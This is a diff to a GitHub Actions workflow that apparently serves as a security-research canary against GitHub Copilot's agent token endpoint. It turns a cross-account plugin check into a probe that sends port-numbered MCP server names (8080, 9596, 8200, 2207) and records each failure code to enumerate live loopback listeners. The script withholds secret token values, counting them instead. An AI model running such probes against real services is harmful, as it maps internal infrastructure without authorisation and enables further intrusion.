@@ -1,4 +1,4 @@
-name: Copilot Setup Cross-Account Private Plugin Read Canary
+name: Copilot Setup Loopback Listener Liveness Enumeration Canary
 
 on:
   workflow_dispatch:
@@ -9,7 +9,7 @@ jobs:
     permissions: {}
     timeout-minutes: 5
     steps:
-      - name: Fixed owned cross-account plugin read check
+      - name: Fixed owned loopback listener liveness check
         shell: bash
         env:
           GHBB_API_TOKEN: >-
@@ -17,7 +17,6 @@ jobs:
         run: |
           set -euo pipefail
           python3 - <<'PY'
-          import hashlib
           import json
           import os
           import re
@@ -25,8 +24,12 @@ jobs:
           import urllib.request
 
           callback = "https://api.individual.githubcopilot.com/agents/swe/agent"
-          server_name = "ghbb-owned-loopback-a-f98f7c2998570b7d"
-          expected_failure_url_sha256 = "d47e56c6a0f6810cbf4235c7cef5407e0da4c0daf78f02b106ba04239dbf71ca"
+          server_names = [
+              "ghbb-enum-8080-f98f7c2998570b7d",
+              "ghbb-enum-9596-f98f7c2998570b7d",
+              "ghbb-enum-8200-f98f7c2998570b7d",
+              "ghbb-enum-2207-f98f7c2998570b7d",
+          ]
           token = os.environ.get("GHBB_API_TOKEN", "")
           event_path = os.environ.get("GITHUB_EVENT_PATH", "")
 
@@ -48,9 +51,7 @@ jobs:
               job_id,
           ))
           tokens_http = "not_attempted"
-          failure_code = "none"
-          server_name_matched = False
-          failure_url_sha_matched = False
+          per_server = {}
           returned_token_count = 0
           body_truncated = False
 
@@ -60,7 +61,7 @@ jobs:
 
           if api_token_present and nonce_present and job_id_valid:
               payload = json.dumps({
-                  "mcp_server_names": [server_name],
+                  "mcp_server_names": server_names,
               }, separators=(",", ":")).encode("utf-8")
               request = urllib.request.Request(
                   f"{callback}/jobs/{job_id}/tokens",
@@ -97,24 +98,14 @@ jobs:
                       value = None
                   if isinstance(value, dict):
                       failures = value.get("failures")
-                      exact_failures = []
                       if isinstance(failures, list):
-                          exact_failures = [
-                              item for item in failures
-                              if isinstance(item, dict) and item.get("server_name") == server_name
-                          ]
-                      if len(exact_failures) == 1:
-                          item = exact_failures[0]
-                          server_name_matched = True
-                          if isinstance(item.get("response_code"), int):
-                              failure_code = str(item["response_code"])
-                          failure_url = item.get("failure_url")
-                          if isinstance(failure_url, str):
-                              failure_url_sha_matched = (
-                                  hashlib.sha256(failure_url.encode("utf-8")).hexdigest()
-                                  == expected_failure_url_sha256
-                              )
-                          failure_url = ""
+                          for item in failures:
+                              if not isinstance(item, dict):
+                                  continue
+                              name = item.get("server_name")
+                              if name in server_names and name not in per_server:
+                                  code = item.get("response_code")
+                                  per_server[name] = str(code) if isinstance(code, int) else "none"
                       for key in ("secret_tokens", "mcp_server_tokens"):
                           values = value.get(key)
                           if isinstance(values, dict):
@@ -122,18 +113,20 @@ jobs:
                                   1 for item in values.values() if isinstance(item, str) and item
                               )
 
-          token = nonce = job_id = server_name = expected_failure_url_sha256 = ""
+          results = " ".join(
+              f"{name.split('-')[2]}={per_server.get(name, 'absent')}" for name in server_names
+          )
+          token = nonce = job_id = ""
+          server_names = []
           print(
-              "GHBB_SETUP_CROSS_ACCOUNT_PLUGIN_V1 "
+              "GHBB_SETUP_LOOPBACK_ENUM_V1 "
               f"api_token_present={str(api_token_present).lower()} "
               f"job_id_valid={str(job_id_valid).lower()} "
               f"nonce_present={str(nonce_present).lower()} "
               f"tokens_http={tokens_http} "
-              f"failure_code={failure_code} "
-              f"server_name_matched={str(server_name_matched).lower()} "
-              f"failure_url_sha_matched={str(failure_url_sha_matched).lower()} "
               f"returned_token_count={returned_token_count} "
-              f"body_truncated={str(body_truncated).lower()}"
+              f"body_truncated={str(body_truncated).lower()} "
+              f"{results}"
           )
           PY
           unset GHBB_API_TOKEN
